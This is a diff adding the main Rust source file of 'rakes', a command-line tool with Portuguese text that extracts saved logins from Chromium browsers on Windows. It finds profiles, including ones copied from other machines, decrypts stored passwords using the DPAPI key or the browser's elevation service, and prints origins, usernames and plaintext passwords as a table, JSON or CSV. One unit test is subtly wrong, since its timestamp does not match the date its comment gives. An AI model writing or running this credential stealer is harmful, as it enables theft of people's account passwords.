@@ -1,0 +1,220 @@
+mod browsers;
+mod crypto;
+mod db;
+mod elevator;
+
+use std::path::PathBuf;
+
+use anyhow::{anyhow, bail, Result};
+use base64::Engine;
+use clap::Parser;
+
+use crate::browsers::Profile;
+
+#[derive(Parser)]
+#[command(
+    name = "rakes",
+    version,
+    about = "Extrai credenciais salvas de navegadores Chromium no Windows"
+)]
+struct Cli {
+    /// Diretório "User Data" de um perfil copiado de outra máquina
+    #[arg(long)]
+    user_data: Option<PathBuf>,
+
+    /// Chave AES-256 em base64 (pula o DPAPI)
+    #[arg(long)]
+    key: Option<String>,
+
+    /// Não tentar o serviço de elevação (desliga v20)
+    #[arg(long)]
+    no_elevated: bool,
+
+    /// Inclui registros com senha ilegível
+    #[arg(long)]
+    all: bool,
+
+    /// Saída JSON
+    #[arg(long)]
+    json: bool,
+
+    /// Saída CSV
+    #[arg(long)]
+    csv: bool,
+}
+
+struct Found {
+    browser: String,
+    profile: String,
+    origin: String,
+    username: String,
+    password: String,
+    last_used: Option<i64>,
+}
+
+fn epoch(us: Option<i64>) -> String {
+    us.filter(|v| *v > 0)
+        .and_then(|v| chrono::DateTime::from_timestamp(v / 1_000_000 - 11_644_473_600, 0))
+        .map(|d| d.format("%Y-%m-%d").to_string())
+        .unwrap_or_else(|| "-".into())
+}
+
+fn main() -> Result<()> {
+    let cli = Cli::parse();
+
+    let profiles: Vec<Profile> = match &cli.user_data {
+        Some(dir) => {
+            if !dir.exists() {
+                bail!("{} não existe", dir.display());
+            }
+            browsers::from_user_data(dir.clone())
+        }
+        None => browsers::discover()?,
+    };
+
+    if profiles.is_empty() {
+        bail!("nenhum perfil de navegador encontrado");
+    }
+
+    let forced_key: Option<[u8; 32]> = match &cli.key {
+        Some(k) => {
+            let raw = base64::engine::general_purpose::STANDARD.decode(k)?;
+            Some(
+                raw.try_into()
+                    .map_err(|_| anyhow!("--key precisa de exatamente 32 bytes em base64"))?,
+            )
+        }
+        None => None,
+    };
+
+    let mut found: Vec<Found> = Vec::new();
+
+    for p in &profiles {
+        eprintln!("[*] {}", p.browser);
+
+        let key = match &forced_key {
+            Some(k) => *k,
+            None => match crypto::key_from_local_state(&p.user_data.join("Local State")) {
+                Ok(k) => k,
+                Err(e) => {
+                    eprintln!("    chave: {e}");
+                    continue;
+                }
+            },
+        };
+
+        let tmp = tempfile::tempdir()?;
+        let copied = db::copy_login_db(&p.dir, tmp.path())?;
+
+        for r in db::rows(&copied)? {
+            if r.blob.is_empty() {
+                continue;
+            }
+
+            let password =
+                match crypto::decrypt_blob(&r.blob, &key, p.clsid.as_ref(), !cli.no_elevated) {
+                    Ok(plain) => plain,
+                    Err(e) => {
+                        if cli.all {
+                            format!("<{e}>")
+                        } else {
+                            continue;
+                        }
+                    }
+                };
+
+            let profile = p
+                .dir
+                .file_name()
+                .map(|n| n.to_string_lossy().to_string())
+                .unwrap_or_default();
+
+            found.push(Found {
+                browser: p.browser.to_string(),
+                profile,
+                origin: r.origin,
+                username: r.username,
+                password,
+                last_used: r.last_used,
+            });
+        }
+    }
+
+    if cli.json {
+        let arr: Vec<_> = found
+            .iter()
+            .map(|f| {
+                serde_json::json!({
+                    "browser": f.browser,
+                    "profile": f.profile,
+                    "origin": f.origin,
+                    "username": f.username,
+                    "password": f.password,
+                    "last_used": f.last_used,
+                })
+            })
+            .collect();
+        println!("{}", serde_json::to_string_pretty(&arr)?);
+        return Ok(());
+    }
+
+    if cli.csv {
+        println!("browser,profile,origin,username,password,last_used");
+        for f in &found {
+            println!(
+                "\"{}\",\"{}\",\"{}\",\"{}\",\"{}\",{}",
+                f.browser,
+                f.profile,
+                f.origin,
+                f.username,
+                f.password,
+                epoch(f.last_used)
+            );
+        }
+        return Ok(());
+    }
+
+    if found.is_empty() {
+        eprintln!("[-] nenhuma credencial legível (tente --all)");
+        return Ok(());
+    }
+
+    let w = found
+        .iter()
+        .map(|f| f.origin.len())
+        .max()
+        .unwrap_or(6)
+        .clamp(6, 34);
+
+    println!(
+        "{:<10} {:<9} {:<w$} {:<22} {}",
+        "NAVEGADOR", "PERFIL", "ORIGEM", "USUARIO", "SENHA", w = w
+    );
+
+    for f in &found {
+        println!(
+            "{:<10} {:<9} {:<w$} {:<22} {}",
+            f.browser, f.profile, f.origin, f.username, f.password, w = w
+        );
+    }
+
+    eprintln!("[+] {} credencial(is)", found.len());
+    Ok(())
+}
+
+#[cfg(test)]
+mod tests {
+    use super::epoch;
+
+    #[test]
+    fn data_vazia_vira_traco() {
+        assert_eq!(epoch(None), "-");
+        assert_eq!(epoch(Some(0)), "-");
+    }
+
+    #[test]
+    fn data_valida_formata() {
+        // 2026-01-01 00:00:00 UTC em microssegundos desde 1601
+        assert_eq!(epoch(Some(13_421_836_800_000_000)), "2026-01-01");
+    }
+}
